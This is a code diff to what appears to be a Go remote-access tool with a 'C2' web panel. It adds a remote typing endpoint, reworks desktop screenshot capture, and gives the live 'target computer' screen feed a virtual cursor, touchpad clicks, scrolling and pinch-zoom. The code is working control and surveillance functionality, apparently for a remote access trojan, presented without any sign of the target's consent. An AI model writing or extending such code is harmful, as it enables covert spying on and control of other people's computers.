@@ -1135,6 +1135,10 @@ func handleTunnelRequest(req TunnelRequest) {
 			handleGhostMove(queryParams, req.Body)
 			responseBody = `{"success":true,"status":"MOVED"}`
 			contentType = "application/json"
+		case path == "/ghost/type" || strings.HasSuffix(path, "/ghost/type"):
+			handleGhostType(queryParams, req.Body)
+			responseBody = `{"success":true,"status":"TYPED"}`
+			contentType = "application/json"
 		case path == "/ghost/frame" || strings.HasSuffix(path, "/ghost/frame"):
 			imgBytes := captureDesktopScreenshot()
 			if len(imgBytes) > 0 {
@@ -1761,12 +1765,27 @@ var (
 
 func captureDesktopScreenshot() []byte {
 	desktopFrameMutex.Lock()
-	if time.Since(lastDesktopCaptureTime) < 40*time.Millisecond && len(latestDesktopFrame) > 0 {
+	if time.Since(lastDesktopCaptureTime) < 30*time.Millisecond && len(latestDesktopFrame) > 0 {
 		data := latestDesktopFrame
 		desktopFrameMutex.Unlock()
 		return data
 	}
 	desktopFrameMutex.Unlock()
+
+	if runtime.GOOS == "darwin" {
+		data := captureNativeMacScreen()
+		if len(data) > 0 {
+			desktopFrameMutex.Lock()
+			latestDesktopFrame = data
+			lastDesktopCaptureTime = time.Now()
+			desktopFrameMutex.Unlock()
+			return data
+		}
+		desktopFrameMutex.Lock()
+		cachedData := latestDesktopFrame
+		desktopFrameMutex.Unlock()
+		return cachedData
+	}
 
 	tmpFile := filepath.Join(os.TempDir(), "labrats_desktop_screen.jpg")
 	defer os.Remove(tmpFile)
@@ -1774,15 +1793,6 @@ func captureDesktopScreenshot() []byte {
 	var cmd *exec.Cmd
 
 	switch runtime.GOOS {
-	case "darwin":
-		if data := captureNativeMacScreen(); len(data) > 0 {
-			desktopFrameMutex.Lock()
-			latestDesktopFrame = data
-			lastDesktopCaptureTime = time.Now()
-			desktopFrameMutex.Unlock()
-			return data
-		}
-		cmd = exec.Command("/usr/sbin/screencapture", "-x", "-t", "jpg", tmpFile)
 	case "windows":
 		psScript := fmt.Sprintf(`
 Add-Type -AssemblyName System.Drawing
@@ -1824,11 +1834,12 @@ $bitmap.Dispose()
 	}
 
 	data, err := os.ReadFile(tmpFile)
-	if (err != nil || len(data) == 0) && runtime.GOOS == "darwin" {
-		tmpPng := filepath.Join(os.TempDir(), "labrats_desktop_screen.png")
-		defer os.Remove(tmpPng)
-		_ = exec.Command("/usr/sbin/screencapture", "-x", "-t", "png", tmpPng).Run()
-		data, err = os.ReadFile(tmpPng)
+	if err == nil && len(data) > 0 {
+		desktopFrameMutex.Lock()
+		latestDesktopFrame = data
+		lastDesktopCaptureTime = time.Now()
+		desktopFrameMutex.Unlock()
+		return data
 	}
 	if err == nil && len(data) > 0 {
 		desktopFrameMutex.Lock()
@@ -2470,15 +2481,69 @@ func renderGhostPage(key string) string {
 <link rel="stylesheet" href="/c2/style.css">
 <style>
 body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !important; }
+
+/* PC Layout Styling */
+.ghost-viewport-box {
+  margin: 15px auto;
+  width: 100%%;
+  max-width: 860px;
+  min-height: 440px;
+  max-height: 58vh;
+  touch-action: none !important;
+  user-select: none !important;
+  -webkit-user-select: none !important;
+  aspect-ratio: 16/9;
+  background: #000;
+  border: 2px solid var(--neon-cyan);
+  border-radius: 12px;
+  overflow: hidden;
+  padding: 8px;
+  cursor: crosshair;
+  box-sizing: border-box;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  position: relative;
+}
+
+.pc-scroll-bar {
+  display: flex;
+  gap: 12px;
+  justify-content: center;
+  margin: 12px auto;
+  width: 100%%;
+  max-width: 860px;
+}
+
+.mobile-touchpad-container {
+  display: none;
+}
+
+/* Mobile Layout Styling */
 @media (max-width: 768px) {
   .ghost-viewport-box {
-    min-height: 230px !important;
-    max-height: 48vh !important;
+    min-height: 280px !important;
+    max-height: 52vh !important;
     margin: 8px auto !important;
     padding: 4px !important;
   }
+  .pc-scroll-bar {
+    display: none !important;
+  }
+  .mobile-touchpad-container {
+    display: flex !important;
+    margin: 12px auto !important;
+    width: 100%% !important;
+    max-width: 1040px !important;
+    gap: 10px !important;
+    align-items: stretch !important;
+    box-sizing: border-box !important;
+  }
   #touchpad-area {
     height: 180px !important;
+  }
+  .zoom-ctrl-btn {
+    display: none !important;
   }
 }
 </style>
@@ -2490,20 +2555,31 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
     <h2 style="color: var(--neon-cyan); text-align: left !important; font-family: 'Orbitron', sans-serif !important; font-size: 1.52rem;">LIVE_DESKTOP_SCREEN_FEED</h2>
     <p style="color: #aaa; font-size: 0.72rem; margin-top: 5px; font-family: monospace; text-align: left;">[INTERACTIVE MODE] Click anywhere on the screen feed to dispatch a remote mouse click.</p>
 
-    <div class="ghost-viewport-box" style="margin: 20px auto; width: 100%%; max-width: 1040px; min-height: 680px; aspect-ratio: 16/9; background: #000; border: 2px solid var(--neon-cyan); border-radius: 12px; overflow: hidden; padding: 10px; cursor: crosshair; box-sizing: border-box; display: flex; align-items: center; justify-content: center; position: relative;">
+    <div class="ghost-viewport-box">
       <div id="ghost-placeholder" style="position: absolute; color: var(--neon-cyan); font-family: 'Orbitron', sans-serif !important; font-size: 1.1rem; letter-spacing: 2px; font-weight: bold; pointer-events: none; text-shadow: 0 0 15px var(--neon-cyan);">REMOTE SCREEN READY</div>
       <img id="desktop-feed" style="width: 100%%; height: 100%%; object-fit: contain; display: none; border-radius: 8px; user-select: none; -webkit-user-drag: none; background: transparent; position: relative; z-index: 2;" src="" alt="" onerror="this.style.display='none'">
+      <div id="virtual-cursor" style="position: absolute; width: 26px; height: 26px; pointer-events: none; z-index: 10; display: none; filter: drop-shadow(0 0 8px #00f2ff);">
+        <svg width="26" height="26" viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg">
+          <path d="M3 3L10.07 19.97L13.58 12.58L20.97 9.07L3 3Z" fill="#00f2ff" stroke="#000" stroke-width="1.5" stroke-linejoin="round"/>
+        </svg>
+      </div>
     </div>
 
-    <div style="margin: 20px auto 10px auto; width: 100%%; max-width: 1040px; display: flex; gap: 10px; box-sizing: border-box;">
+    <!-- Dedicated PC Scroll Controls -->
+    <div class="pc-scroll-bar">
+      <button type="button" onclick="dispatchBtnScroll('up')" class="btn btn-small" style="flex: 1; border-color: var(--neon-cyan) !important; color: var(--neon-cyan) !important; background: rgba(0, 242, 255, 0.1) !important; font-family: 'Orbitron', sans-serif !important; font-size: 0.8rem !important; padding: 10px 0 !important;">▲ SCROLL UP</button>
+      <button type="button" onclick="dispatchBtnScroll('down')" class="btn btn-small" style="flex: 1; border-color: var(--neon-cyan) !important; color: var(--neon-cyan) !important; background: rgba(0, 242, 255, 0.1) !important; font-family: 'Orbitron', sans-serif !important; font-size: 0.8rem !important; padding: 10px 0 !important;">▼ SCROLL DOWN</button>
+    </div>
+
+    <div style="margin: 15px auto 10px auto; width: 100%%; max-width: 860px; display: flex; gap: 10px; box-sizing: border-box;">
       <input type="text" id="remote-text-input" placeholder="Type text to dispatch onto target computer..." onkeydown="if(event.key==='Enter') sendTargetText()" style="flex: 1; padding: 12px 16px; background: rgba(4, 8, 12, 0.75); border: 1px solid var(--neon-cyan); color: #fff; font-family: 'JetBrains Mono', monospace; font-size: 0.85rem; border-radius: 8px; outline: none; box-sizing: border-box;">
       <button type="button" onclick="sendTargetText()" class="btn btn-small" style="border-color: var(--neon-green) !important; color: var(--neon-green) !important; background: rgba(57, 255, 20, 0.1) !important; padding: 0 24px !important; font-family: 'Orbitron', sans-serif !important; flex-shrink: 0;">SEND TEXT</button>
     </div>
 
-    <!-- Touchpad & Vertical Scroll Strip Widget -->
-    <div style="margin: 15px auto; width: 100%%; max-width: 1040px; display: flex; gap: 12px; justify-content: center; align-items: stretch; box-sizing: border-box;">
+    <!-- Mobile Touchpad & Scroll Buttons Container -->
+    <div class="mobile-touchpad-container">
       <!-- Touchpad Area -->
-      <div id="touchpad-area" style="flex: 1; height: 338px; background: rgba(4, 10, 18, 0.85); border: 1px solid rgba(0, 242, 255, 0.35); border-radius: 16px; position: relative; cursor: crosshair; user-select: none; -webkit-user-select: none; touch-action: none; display: flex; align-items: center; justify-content: center; box-shadow: 0 0 20px rgba(0, 242, 255, 0.1);">
+      <div id="touchpad-area" style="flex: 1; height: 180px; background: rgba(4, 10, 18, 0.85); border: 1px solid rgba(0, 242, 255, 0.35); border-radius: 16px; position: relative; cursor: crosshair; user-select: none; -webkit-user-select: none; touch-action: none; display: flex; align-items: center; justify-content: center; box-shadow: 0 0 20px rgba(0, 242, 255, 0.1);">
         <div style="position: absolute; top: 12px; left: 14px; color: var(--neon-cyan); font-size: 1rem; opacity: 0.8; font-family: monospace; pointer-events: none;">┌</div>
         <div style="position: absolute; top: 12px; right: 14px; color: var(--neon-cyan); font-size: 1rem; opacity: 0.8; font-family: monospace; pointer-events: none;">┐</div>
         <div style="position: absolute; bottom: 12px; left: 14px; color: var(--neon-cyan); font-size: 1rem; opacity: 0.8; font-family: monospace; pointer-events: none;">└</div>
@@ -2511,8 +2587,8 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
         <span style="color: rgba(255,255,255,0.6); font-family: 'Orbitron', sans-serif !important; font-size: 0.95rem; letter-spacing: 2px; pointer-events: none;">Touchpad</span>
       </div>
 
-      <!-- Slim Arrow Scroll Buttons -->
-      <div style="display: flex; flex-direction: column; gap: 8px; width: 48px; box-sizing: border-box; flex-shrink: 0;">
+      <!-- Mobile Slim Arrow Scroll Buttons -->
+      <div style="display: flex; flex-direction: column; gap: 8px; width: 54px; box-sizing: border-box; flex-shrink: 0;">
         <button type="button" onclick="dispatchBtnScroll('up')" class="btn btn-small" style="flex: 1; padding: 0 !important; border-color: var(--neon-cyan) !important; color: var(--neon-cyan) !important; background: rgba(0, 242, 255, 0.12) !important; font-family: sans-serif !important; font-size: 1.25rem !important; display: flex; align-items: center; justify-content: center; box-shadow: 0 0 10px rgba(0, 242, 255, 0.15); border-radius: 10px !important;" title="Scroll Up">▲</button>
         <button type="button" onclick="dispatchBtnScroll('down')" class="btn btn-small" style="flex: 1; padding: 0 !important; border-color: var(--neon-cyan) !important; color: var(--neon-cyan) !important; background: rgba(0, 242, 255, 0.12) !important; font-family: sans-serif !important; font-size: 1.25rem !important; display: flex; align-items: center; justify-content: center; box-shadow: 0 0 10px rgba(0, 242, 255, 0.15); border-radius: 10px !important;" title="Scroll Down">▼</button>
       </div>
@@ -2520,9 +2596,9 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
 
     <div style="display: flex; gap: 10px; justify-content: center; flex-wrap: wrap; margin-top: 15px;">
       <button id="ghost-toggle-btn" onclick="toggleGhostStream()" class="btn btn-small" style="border-color: var(--neon-cyan); color: var(--neon-cyan); background: rgba(0, 242, 255, 0.08); font-family: 'Orbitron', sans-serif !important; min-width: 140px;">START STREAM</button>
-      <button onclick="adjustZoom(0.25)" class="btn btn-small" style="border-color: var(--neon-yellow); color: var(--neon-yellow); background: rgba(255, 255, 0, 0.08); font-family: 'Orbitron', sans-serif !important;">🔍+ ZOOM IN</button>
-      <button onclick="adjustZoom(-0.25)" class="btn btn-small" style="border-color: var(--neon-yellow); color: var(--neon-yellow); background: rgba(255, 255, 0, 0.08); font-family: 'Orbitron', sans-serif !important;">🔍- ZOOM OUT</button>
-      <button onclick="adjustZoom(0)" class="btn btn-small" style="border-color: #555; color: #aaa; background: transparent; font-family: 'Orbitron', sans-serif !important;">↺ RESET (<span id="zoom-val">100%%</span>)</button>
+      <button onclick="adjustZoom(0.25)" class="btn btn-small zoom-ctrl-btn" style="border-color: var(--neon-yellow); color: var(--neon-yellow); background: rgba(255, 255, 0, 0.08); font-family: 'Orbitron', sans-serif !important;">🔍+ ZOOM IN</button>
+      <button onclick="adjustZoom(-0.25)" class="btn btn-small zoom-ctrl-btn" style="border-color: var(--neon-yellow); color: var(--neon-yellow); background: rgba(255, 255, 0, 0.08); font-family: 'Orbitron', sans-serif !important;">🔍- ZOOM OUT</button>
+      <button onclick="adjustZoom(0)" class="btn btn-small zoom-ctrl-btn" style="border-color: #555; color: #aaa; background: transparent; font-family: 'Orbitron', sans-serif !important;">↺ RESET (<span id="zoom-val">100%%</span>)</button>
       <button onclick="snapGhostScreenshot()" class="btn btn-small" style="border-color: var(--neon-green); color: var(--neon-green); background: rgba(57, 255, 20, 0.08); font-family: 'Orbitron', sans-serif !important;">SNAP SCREENSHOT</button>
     </div>
 
@@ -2530,8 +2606,40 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
   </div>
 </div>
 <script>
+// Global State Variables (Declared at top to prevent ReferenceError)
 let ghostStreamActive = false;
 let currentZoom = 1.0;
+let panX = 0;
+let panY = 0;
+let initialPinchDist = null;
+let initialZoom = 1.0;
+let isPanning = false;
+let panStartX = 0;
+let panStartY = 0;
+let virtualX = 50;
+let virtualY = 50;
+
+function updateFeedTransform() {
+  const feed = document.getElementById('desktop-feed');
+  if (feed) {
+    feed.style.transform = 'translate(' + panX + 'px, ' + panY + 'px) scale(' + currentZoom + ')';
+    feed.style.transformOrigin = 'center center';
+    feed.style.transition = isPanning ? 'none' : 'transform 0.15s ease-out';
+  }
+  const val = document.getElementById('zoom-val');
+  if (val) val.innerText = Math.round(currentZoom * 100) + '%';
+}
+
+function adjustZoom(delta) {
+  if (delta === 0) {
+    currentZoom = 1.0;
+    panX = 0;
+    panY = 0;
+  } else {
+    currentZoom = Math.max(0.8, Math.min(4.0, currentZoom + delta));
+  }
+  updateFeedTransform();
+}
 
 function dispatchBtnScroll(dir) {
   const dy = (dir === 'up') ? 6 : -6;
@@ -2555,8 +2663,20 @@ window.addEventListener('DOMContentLoaded', function() {
     feed.addEventListener('click', function(e) {
       e.preventDefault();
       const rect = feed.getBoundingClientRect();
-      const px = Math.round(((e.clientX - rect.left) / rect.width) * 100);
-      const py = Math.round(((e.clientY - rect.top) / rect.height) * 100);
+      const relX = e.clientX - rect.left;
+      const relY = e.clientY - rect.top;
+      const px = Math.round((relX / rect.width) * 100);
+      const py = Math.round((relY / rect.height) * 100);
+
+      const vc = document.getElementById('virtual-cursor');
+      if (vc && window.innerWidth <= 768 && ghostStreamActive) {
+        vc.style.left = (feed.offsetLeft + relX) + 'px';
+        vc.style.top = (feed.offsetTop + relY) + 'px';
+        vc.style.display = 'block';
+      } else if (vc) {
+        vc.style.display = 'none';
+      }
+
       const statusEl = document.getElementById('ghost-status');
       if (statusEl) {
         statusEl.innerText = 'STATUS: DISPATCHED_CLICK -> X:' + px + '% Y:' + py + '%';
@@ -2566,7 +2686,26 @@ window.addEventListener('DOMContentLoaded', function() {
     });
   }
 
-  // Touchpad Relative Mouse Movement & Tap Interaction
+  // Virtual Pointer Target State (0% to 100%)
+  let virtualX = 50;
+  let virtualY = 50;
+
+  function updateVirtualCursorUI() {
+    const feed = document.getElementById('desktop-feed');
+    const vc = document.getElementById('virtual-cursor');
+    if (feed && vc && ghostStreamActive && window.innerWidth <= 768) {
+      const rect = feed.getBoundingClientRect();
+      const posX = feed.offsetLeft + (rect.width * virtualX / 100);
+      const posY = feed.offsetTop + (rect.height * virtualY / 100);
+      vc.style.left = posX + 'px';
+      vc.style.top = posY + 'px';
+      vc.style.display = 'block';
+    } else if (vc) {
+      vc.style.display = 'none';
+    }
+  }
+
+  // Touchpad Virtual Pointer Movement & Tap
   const tp = document.getElementById('touchpad-area');
   if (tp) {
     let tpLastX = null;
@@ -2575,11 +2714,13 @@ window.addEventListener('DOMContentLoaded', function() {
 
     function handleTouchpadMove(cX, cY) {
       if (tpLastX !== null && tpLastY !== null) {
-        const dx = Math.round((cX - tpLastX) * 1.5);
-        const dy = Math.round((cY - tpLastY) * 1.5);
-        if (Math.abs(dx) > 1 || Math.abs(dy) > 1) {
+        const deltaX = (cX - tpLastX) * 0.45;
+        const deltaY = (cY - tpLastY) * 0.45;
+        if (Math.abs(deltaX) > 0.1 || Math.abs(deltaY) > 0.1) {
           tpMoved = true;
-          fetch(getEndpointUrl('ghost/move?dx=' + dx + '&dy=' + dy));
+          virtualX = Math.min(100, Math.max(0, virtualX + deltaX));
+          virtualY = Math.min(100, Math.max(0, virtualY + deltaY));
+          updateVirtualCursorUI();
           tpLastX = cX;
           tpLastY = cY;
         }
@@ -2604,6 +2745,16 @@ window.addEventListener('DOMContentLoaded', function() {
     }, { passive: true });
 
     tp.addEventListener('touchend', function(e) {
+      if (!tpMoved) {
+        const px = Math.round(virtualX);
+        const py = Math.round(virtualY);
+        const statusEl = document.getElementById('ghost-status');
+        if (statusEl) {
+          statusEl.innerText = 'STATUS: VIRTUAL_CLICK -> X:' + px + '% Y:' + py + '%';
+          statusEl.style.color = 'var(--neon-green)';
+        }
+        fetch(getEndpointUrl('ghost/click?percentX=' + px + '&percentY=' + py));
+      }
       tpLastX = null;
       tpLastY = null;
     });
@@ -2621,6 +2772,16 @@ window.addEventListener('DOMContentLoaded', function() {
     });
 
     tp.addEventListener('mouseup', function(e) {
+      if (!tpMoved) {
+        const px = Math.round(virtualX);
+        const py = Math.round(virtualY);
+        const statusEl = document.getElementById('ghost-status');
+        if (statusEl) {
+          statusEl.innerText = 'STATUS: VIRTUAL_CLICK -> X:' + px + '% Y:' + py + '%';
+          statusEl.style.color = 'var(--neon-green)';
+        }
+        fetch(getEndpointUrl('ghost/click?percentX=' + px + '&percentY=' + py));
+      }
       tpLastX = null;
       tpLastY = null;
     });
@@ -2662,23 +2823,52 @@ window.addEventListener('DOMContentLoaded', function() {
     strip.addEventListener('mouseleave', function() { lastY = null; });
     strip.addEventListener('mouseup', function() { lastY = null; });
   }
-});
 
-function adjustZoom(delta) {
-  if (delta === 0) {
-    currentZoom = 1.0;
-  } else {
-    currentZoom = Math.max(1.0, Math.min(3.0, currentZoom + delta));
+  // Touch Pinch-to-Zoom & Panning Engine (Page Scroll Prevention Enabled)
+  const feedBox = document.querySelector('.ghost-viewport-box');
+  if (feedBox) {
+    feedBox.addEventListener('touchstart', function(e) {
+      if (e.touches.length === 2) {
+        e.preventDefault();
+        initialPinchDist = Math.hypot(
+          e.touches[0].clientX - e.touches[1].clientX,
+          e.touches[0].clientY - e.touches[1].clientY
+        );
+        initialZoom = currentZoom;
+      } else if (e.touches.length === 1 && currentZoom > 1.05) {
+        e.preventDefault();
+        isPanning = true;
+        panStartX = e.touches[0].clientX - panX;
+        panStartY = e.touches[0].clientY - panY;
+      }
+    }, { passive: false });
+
+    feedBox.addEventListener('touchmove', function(e) {
+      if (e.touches.length === 2 && initialPinchDist !== null) {
+        e.preventDefault();
+        const currentDist = Math.hypot(
+          e.touches[0].clientX - e.touches[1].clientX,
+          e.touches[0].clientY - e.touches[1].clientY
+        );
+        if (initialPinchDist > 0) {
+          const factor = currentDist / initialPinchDist;
+          currentZoom = Math.max(0.8, Math.min(4.0, initialZoom * factor));
+          updateFeedTransform();
+        }
+      } else if (e.touches.length === 1 && isPanning) {
+        e.preventDefault();
+        panX = e.touches[0].clientX - panStartX;
+        panY = e.touches[0].clientY - panStartY;
+        updateFeedTransform();
+      }
+    }, { passive: false });
+
+    feedBox.addEventListener('touchend', function(e) {
+      if (e.touches.length < 2) initialPinchDist = null;
+      if (e.touches.length === 0) isPanning = false;
+    });
   }
-  const feed = document.getElementById('desktop-feed');
-  if (feed) {
-    feed.style.transform = 'scale(' + currentZoom + ')';
-    feed.style.transformOrigin = 'center center';
-    feed.style.transition = 'transform 0.2s ease-out';
-  }
-  const val = document.getElementById('zoom-val');
-  if (val) val.innerText = Math.round(currentZoom * 100) + '%';
-}
+});
 
 function dispatchScroll(dir) {
   const statusEl = document.getElementById('ghost-status');
@@ -2717,11 +2907,6 @@ function sendTargetText() {
         statusEl.style.color = 'var(--neon-cyan)';
       }
     }, 1500);
-
-    // Auto-start live stream on page load
-    if (!ghostStreamActive) {
-      toggleGhostStream();
-    }
   });
 }
 
@@ -2781,9 +2966,11 @@ function toggleGhostStream() {
   const placeholder = document.getElementById('ghost-placeholder');
   const feed = document.getElementById('desktop-feed');
   const statusEl = document.getElementById('ghost-status');
+  const vc = document.getElementById('virtual-cursor');
 
   if (ghostStreamActive) {
     ghostStreamActive = false;
+    if (vc) vc.style.display = 'none';
     if (btn) {
       btn.innerText = 'START STREAM';
       btn.style.borderColor = 'var(--neon-cyan)';
